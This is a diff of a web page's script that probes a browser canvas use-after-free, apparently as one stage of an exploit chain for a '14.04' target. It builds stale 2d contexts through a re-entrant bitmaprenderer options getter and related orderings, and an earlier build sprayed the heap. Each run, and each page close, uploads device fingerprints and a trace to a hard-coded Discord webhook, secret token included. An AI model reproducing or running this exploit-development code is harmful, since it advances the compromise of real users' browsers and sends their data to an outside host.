@@ -52,21 +52,28 @@ a{color:#8ab4ff;text-decoration:none}
 <main id="scroll"><div id="log"></div></main>
 
 <script>
-/* 14.04 userland stage, build 4.
+/* 14.04 userland stage, build 5.
 
-   CONTROL FIRST. black pixels out of both views prove nothing on their own:
-   a locked build can refuse to hand back canvas pixels at all, in which case
-   every read returns 0,0,0 no matter how healthy the context is. so a plain
-   canvas is painted and read BEFORE the UAF is built. if the control reads
-   back its own colour, reads work and a black stale view means something. if
-   the control is black too, this build blocks readback and no verdict about
-   the UAF can be made from pixels at all.
+   Build 4 answered one question: with pixel readback proven by a control
+   canvas, a 2d context installed during the bitmaprenderer hand-off reads
+   black and so does the canvas. Same on both sides = the old context is
+   DETACHED. Detached is not exploitable: it draws into nothing.
 
-   everything here is traced into one .txt and uploaded. */
+   So build 5 stops assuming one construction and runs three:
+
+     A   2d installed inside the getContext('bitmaprenderer') options getter
+     B   bitmaprenderer first, then try for a 2d on the same canvas
+     C   plain 2d first, then bitmaprenderer, no re-entrancy
+
+   Each one is painted, then read back from BOTH sides. Only a variant where
+   the two views disagree has actually left a dangling pointer behind. That is
+   the one worth grooming, and it is the only thing this page is looking for.
+
+   ASCII only in the uploaded file: it gets read in tools that mangle utf-8. */
 
 var URL_ = 'https://discord.com/api/webhooks/1578463394648825996/FyNtxh0GrK8Amz9sJOlkreg3T0TuKdHd18NAPTbKV89eu5q46EMCsnKIYGuBD9Xqs88q';
 var NL = String.fromCharCode(10);
-var BUILD = 4;
+var BUILD = 5;
 
 var $ = function(i){ return document.getElementById(i) };
 var TRACE = [];
@@ -86,34 +93,52 @@ function setState(k,t){ $('dot').className='dot '+(k||''); $('state').textConten
 function cursor(){ var c=document.createElement('span'); c.className='cursor'; $('log').appendChild(c) }
 function typeOf(o){ try{ return Object.prototype.toString.call(o) }catch(e){ return '?' } }
 function errText(e){ return (e && e.message) ? (e.name+': '+e.message) : String(e) }
-
-function pxOf(ctx, x, y){
-  try{
-    var d = ctx.getImageData(x,y,1,1).data;
-    return [d[0],d[1],d[2],d[3]];
-  }catch(e){ return 'throw '+errText(e) }
+function eqColor(x,y){
+  if(!x || x.constructor!==Array || !y || y.constructor!==Array) return null;
+  return x[0]===y[0] && x[1]===y[1] && x[2]===y[2];
 }
+function pxOf(ctx,x,y){
+  try{ var d=ctx.getImageData(x,y,1,1).data; return [d[0],d[1],d[2],d[3]] }
+  catch(e){ return null }
+}
+
+var RESULTS = [];
 
 function upload(reason, verdict){
   if(ENDED) return;
   ENDED = true;
+  var table = [];
+  for(var i=0;i<RESULTS.length;i++){
+    var r = RESULTS[i];
+    table.push('  ' + r.id + '  ' + pad(r.name,18) +
+               ' stale=' + pad(r.sp===null?'--':String(r.sp),16) +
+               ' canvas=' + pad(r.cp===null?'--':String(r.cp),16) +
+               ' ' + (r.same===null?'n/a':(r.same?'same':'DIVERGED')));
+    if(r.note) table.push('       note: ' + r.note);
+    if(r.err)  table.push('       err : ' + r.err);
+  }
+
   var text = [
-    'glycerins 14.04 · stage build ' + BUILD,
-    'reason   : ' + reason,
+    'glycerins 14.04 - stage build ' + BUILD,
+    'result   : ' + reason,
     'verdict  : ' + verdict,
     'when     : ' + new Date().toISOString(),
     'href     : ' + location.href,
     'ua       : ' + navigator.userAgent,
-    'platform : ' + navigator.platform + '  cores=' + navigator.hardwareConcurrency,
+    'platform : ' + navigator.platform + ' cores=' + navigator.hardwareConcurrency,
     'screen   : ' + screen.width + 'x' + screen.height + ' dpr=' + devicePixelRatio +
                  ' viewport=' + innerWidth + 'x' + innerHeight,
+    '',
+    '== variants ' + '='.repeat(54),
+    table.join(NL),
     '',
     '== trace ' + '='.repeat(58),
     TRACE.join(NL),
     ''
   ].join(NL);
+
   var name = 'glycerins-stage-1404-b' + BUILD + '-' + Date.now() + '.txt';
-  var summary = 'glycerins stage b' + BUILD + ' · ' + verdict + ' · ' + TRACE.length + ' lines';
+  var summary = 'glycerins stage b' + BUILD + ' - ' + verdict + ' - ' + RESULTS.length + ' variants';
   try{
     var fd = new FormData();
     fd.append('payload_json', JSON.stringify({ content: '```'+NL+summary+NL+'```' }));
@@ -126,157 +151,152 @@ function upload(reason, verdict){
   }catch(e){}
 }
 
-/* ---------- 0. control: does this build give pixels back at all ---------- */
+/* ---------- control: does this build hand pixels back ---------- */
 
 stage('BOOT','stage=1404-userland-probe build='+BUILD,'dim');
 
 var ctl = document.createElement('canvas');
 ctl.width = 64; ctl.height = 64;
-var cctx = null, ctrlPx = null, ctrlUrl = null;
+var cctx = null, ctrlPx = null;
 try{
   cctx = ctl.getContext('2d');
   cctx.fillStyle = '#aabbcc';
   cctx.fillRect(0,0,64,64);
-  ctrlPx = pxOf(cctx, 8, 8);
-  ctrlUrl = String(ctl.toDataURL()).length;
+  ctrlPx = pxOf(cctx,8,8);
 }catch(e){ stage('CTRL','EXCEPTION '+errText(e),'bad') }
 
-stage('CTRL','fill=#aabbcc px='+String(ctrlPx)+' url='+(ctrlUrl===null?'n/a':ctrlUrl+'B'),'dim');
+var readback = !!(ctrlPx && ctrlPx[0]===0xAA && ctrlPx[1]===0xBB && ctrlPx[2]===0xCC);
+stage('CTRL','px='+String(ctrlPx), readback?'ok':'warn');
+stage('CTRL-STATE', readback ? 'readback-works' : 'readback-blocked', readback?'ok':'bad');
 
-var readback = (ctrlPx && ctrlPx.constructor===Array &&
-                ctrlPx[0]===0xAA && ctrlPx[1]===0xBB && ctrlPx[2]===0xCC);
-stage('CTRL-STATE', readback ? 'readback-works' : 'readback-blocked-or-broken',
-      readback ? 'ok' : 'warn');
-
-/* ---------- 1. build the swap ---------- */
-
-var cv = document.createElement('canvas');
-cv.width = 256; cv.height = 256;
-
-var leak = null, fired = 0, bmp = null;
-
-var opts = {};
-try{
-  Object.defineProperty(opts, 'alpha', {
-    get: function(){
-      fired++;
-      try{
-        leak = cv.getContext('2d');
-        if(leak){ leak.lineWidth = 1337; leak.globalAlpha = 0.1337; }
-      }catch(e){}
-      return true;
-    }
-  });
-}catch(e){ stage('OPTS','FAIL '+errText(e),'bad') }
-
-stage('TRIGGER',"getContext('bitmaprenderer', options)",'dim');
-
-try{ bmp = cv.getContext('bitmaprenderer', opts) }catch(e){ stage('TRIGGER','EXCEPTION '+errText(e),'bad') }
-
-stage('GETTER','fired='+fired+' leak='+(leak?'ctx canvas-same='+(leak.canvas===cv):'none'),
-      leak ? 'ok' : 'warn');
-stage('BITMAP','type='+(bmp?typeOf(bmp):'null')+
-      ' transferToImageBitmap='+(bmp?(typeof bmp.transferToImageBitmap):'n/a')+
-      ' transferFrom='+(bmp?(typeof bmp.transferFromImageBitmap):'n/a'), bmp?'ok':'warn');
-
-if(!bmp){
-  stage('VERDICT','GUARDED no-bitmaprenderer-context','bad');
-  setState('bad','guarded'); upload('no bmp', 'GUARDED'); cursor();
-} else if(!leak){
-  stage('VERDICT','GUARDED getter-never-installed-2d','bad');
-  setState('bad','guarded'); upload('no stale ctx', 'GUARDED'); cursor();
+if(!readback){
+  stage('VERDICT','INCONCLUSIVE this build does not return canvas pixels','warn');
+  setState('warn','no readback');
+  upload('readback blocked','INCONCLUSIVE');
+  cursor();
 } else {
-
-  var stale = leak;
-  stage('STATE','cv='+cv.width+'x'+cv.height+' stale.canvas===cv='+(stale.canvas===cv)+
-        ' bmp.width='+(bmp.width===undefined?'absent':bmp.width),'dim');
-
-  stale.fillStyle = '#aabbcc';
-  stage('FILL','set=#aabbcc read='+stale.fillStyle,'dim');
-
-  var n = 64, spray = [];
-  try{
-    for(var i=0;i<n;i++){
-      var a = new ArrayBuffer(0x1000);
-      var u = new Uint8Array(a);
-      u[0]=0xAA; u[1]=0xBB; u[2]=0xCC;
-      spray.push(a);
-    }
-    stage('SPRAY','n='+n+' bytes='+(n*0x1000),'dim');
-  }catch(e){ stage('SPRAY','FAIL '+errText(e),'bad') }
-
-  var wrote = false, wErr = null;
-  try{
-    stale.fillRect(0,0,256,256);
-    wrote = true;
-  }catch(e){ wErr = errText(e) }
-  stage('WRITE', wrote ? 'fillRect ok' : 'FAIL '+wErr, wrote?'ok':'bad');
-
-  var sp = pxOf(stale, 128, 128);
-  stage('READ-STALE','px='+String(sp), (sp && sp[0]===0xAA)?'ok':'dim');
-
-  var urlAfter = null;
-  try{ urlAfter = String(cv.toDataURL()).length }catch(e){ urlAfter = 'throw' }
-  stage('TOURL','after-write='+urlAfter+'B ctl='+(ctrlUrl===null?'n/a':ctrlUrl+'B'),'dim');
-
-  /* canvas side, decoded from the serialised bitmap */
-  var img = new Image();
-  img.onload = function(){
-    var cp = null, cErr = null;
-    try{
-      var o = document.createElement('canvas');
-      o.width = cv.width; o.height = cv.height;
-      var c = o.getContext('2d');
-      c.drawImage(img, 0, 0);
-      var d = c.getImageData(128,128,1,1).data;
-      cp = [d[0],d[1],d[2],d[3]];
-    }catch(e){ cErr = errText(e) }
-    stage('READ-CANVAS', cErr ? 'FAIL '+cErr : 'px='+String(cp), cErr?'bad':'dim');
-
-    function eqColor(x,y){
-      if(!x || x.constructor!==Array || !y || y.constructor!==Array) return null;
-      return x[0]===y[0] && x[1]===y[1] && x[2]===y[2];
-    }
-    var same = eqColor(sp, cp);
-
-    var verdict, why, kind, state, tag;
-    if(!readback){
-      verdict = 'INCONCLUSIVE'; tag = 'PIXELS-BLOCKED';
-      why = 'control-canvas-did-not-read-back (' + String(ctrlPx) + ')';
-      kind = 'warn'; state = 'no pixel readback';
-    } else if(!wrote){
-      verdict = 'GUARDED'; tag = 'WRITE-REFUSED';
-      why = wErr || 'fillRect threw'; kind = 'bad'; state = 'guarded';
-    } else if(same === null){
-      verdict = 'CANNOT-COMPARE'; tag = 'UNREADABLE';
-      why = 'one-side-unreadable stale=' + String(sp) + ' canvas=' + String(cp);
-      kind = 'bad'; state = 'incomplete';
-    } else if(same){
-      verdict = 'SAME-BACKING'; tag = 'NO-DIVERGENCE';
-      why = 'both-views-read-' + sp[0] + ',' + sp[1] + ',' + sp[2];
-      kind = 'dim'; state = 'no divergence';
-    } else {
-      verdict = 'DIVERGENT'; tag = 'UAF-LIVE';
-      why = 'stale=' + sp.join(',') + ' canvas=' + cp.join(',');
-      kind = 'warn'; state = 'divergent';
-    }
-
-    stage(tag, why, kind);
-    if(!readback) stage('NOTE','cannot-verdict-a-uaf-on-a-build-that-hides-pixels','dim');
-
-    setState(kind, state);
-    upload(tag, verdict);
-    cursor();
-  };
-  img.onerror = function(){
-    stage('READ-CANVAS','FAIL image-decode','bad');
-    stage('VERDICT', readback ? 'CANNOT-COMPARE' : 'INCONCLUSIVE',
-          readback ? 'bad' : 'warn');
-    upload('img fail', readback ? 'CANNOT-COMPARE' : 'INCONCLUSIVE');
-    cursor();
-  };
-  try{ img.src = cv.toDataURL() }catch(e){ img.onerror() }
+  runAll();
 }
 
-window.addEventListener('pagehide', function(){ upload('page closed', 'closed') });
+/* ---------- variants ---------- */
+
+function buildA(){
+  var cv=document.createElement('canvas'); cv.width=128; cv.height=128;
+  var leak=null, fired=0, opts={};
+  try{
+    Object.defineProperty(opts,'alpha',{ get:function(){
+      fired++;
+      try{ leak=cv.getContext('2d') }catch(e){}
+      return true;
+    }});
+  }catch(e){}
+  var bmp=null;
+  try{ bmp=cv.getContext('bitmaprenderer',opts) }catch(e){}
+  return { cv:cv, stale:leak, bmp:bmp, note:'getter-fired='+fired };
+}
+
+function buildB(){
+  var cv=document.createElement('canvas'); cv.width=128; cv.height=128;
+  var bmp=null, d2=null, er=null;
+  try{ bmp=cv.getContext('bitmaprenderer') }catch(e){ er=errText(e) }
+  try{ d2=cv.getContext('2d') }catch(e){ er=errText(e) }
+  return { cv:cv, stale:d2, bmp:bmp,
+           note:'2d-after-bmp='+(d2?'returned':'null')+(er?(' '+er):'') };
+}
+
+function buildC(){
+  var cv=document.createElement('canvas'); cv.width=128; cv.height=128;
+  var d2=null, bmp=null, er=null;
+  try{ d2=cv.getContext('2d') }catch(e){ er=errText(e) }
+  try{ bmp=cv.getContext('bitmaprenderer') }catch(e){ er=errText(e) }
+  return { cv:cv, stale:d2, bmp:bmp, note:'plain-order'+(er?(' '+er):'') };
+}
+
+var VARIANTS = [
+  { id:'A', name:'2d-via-getter', build:buildA },
+  { id:'B', name:'bmp-then-2d',   build:buildB },
+  { id:'C', name:'2d-then-bmp',   build:buildC }
+];
+
+function runOne(v, cb){
+  var r = { id:v.id, name:v.name, note:'', sp:null, cp:null, same:null, err:null };
+  var o;
+  try{ o = v.build() }catch(e){ r.err='build '+errText(e); return cb(r) }
+  r.note = o.note || '';
+
+  if(!o.bmp){ r.err = 'no bitmaprenderer context'; return cb(r) }
+  if(!o.stale){ r.err = 'no 2d context handed back'; return cb(r) }
+
+  try{
+    o.stale.fillStyle='#aabbcc';
+    o.stale.fillRect(0,0,o.cv.width,o.cv.height);
+  }catch(e){ r.err = 'write '+errText(e) }
+
+  var mx = o.cv.width>>1, my = o.cv.height>>1;
+  r.sp = pxOf(o.stale,mx,my);
+
+  var img = new Image();
+  img.onload = function(){
+    try{
+      var out=document.createElement('canvas');
+      out.width=o.cv.width; out.height=o.cv.height;
+      var c=out.getContext('2d');
+      c.drawImage(img,0,0);
+      var d=c.getImageData(mx,my,1,1).data;
+      r.cp=[d[0],d[1],d[2],d[3]];
+    }catch(e){ r.err = 'canvas read '+errText(e) }
+    r.same = eqColor(r.sp,r.cp);
+    cb(r);
+  };
+  img.onerror = function(){ r.err='image decode'; cb(r) };
+  try{ img.src = o.cv.toDataURL() }catch(e){ r.err='toDataURL '+errText(e); cb(r) }
+}
+
+function runAll(){
+  var i = 0;
+  (function next(){
+    if(i >= VARIANTS.length) return finish();
+    var v = VARIANTS[i++];
+    runOne(v, function(r){
+      RESULTS.push(r);
+      var label = r.sp===null ? '--' : (r.same===null ? 'n/a' : (r.same ? 'same' : 'DIVERGED'));
+      stage('VAR-' + r.id, pad(v.name,16) + ' stale=' + String(r.sp) +
+            ' canvas=' + String(r.cp) + ' -> ' + label,
+            r.same===false ? 'warn' : (r.same===true ? 'dim' : 'bad'));
+      setTimeout(next, 120);
+    });
+  })();
+}
+
+function finish(){
+  var diverged = [], blocked = [];
+  for(var i=0;i<RESULTS.length;i++){
+    if(RESULTS[i].same === false) diverged.push(RESULTS[i].id);
+    if(RESULTS[i].same === null) blocked.push(RESULTS[i].id);
+  }
+
+  var verdict, why, kind, state;
+  if(diverged.length){
+    verdict = 'DIVERGENT-' + diverged.join('+');
+    why = 'stale and canvas read different memory in ' + diverged.join(', ');
+    kind = 'warn'; state = 'divergent';
+  } else {
+    verdict = 'DETACHED';
+    why = 'every construction hands back a dead context: no divergence, nothing to groom yet';
+    kind = 'dim'; state = 'detached';
+  }
+
+  stage('SUMMARY', verdict, kind);
+  stage('MEANING', why, kind);
+  if(blocked.length){
+    stage('PARTIAL', 'could not compare ' + blocked.join(',') + ' (unreadable side)', 'warn');
+  }
+  stage('NEXT', 'a kernel write is a separate bug; this page cannot supply one', 'dim');
+
+  setState(kind, state);
+  upload(verdict, verdict);
+  cursor();
+}
+
+window.addEventListener('pagehide', function(){ upload('page closed','closed') });
 </script></body></html>
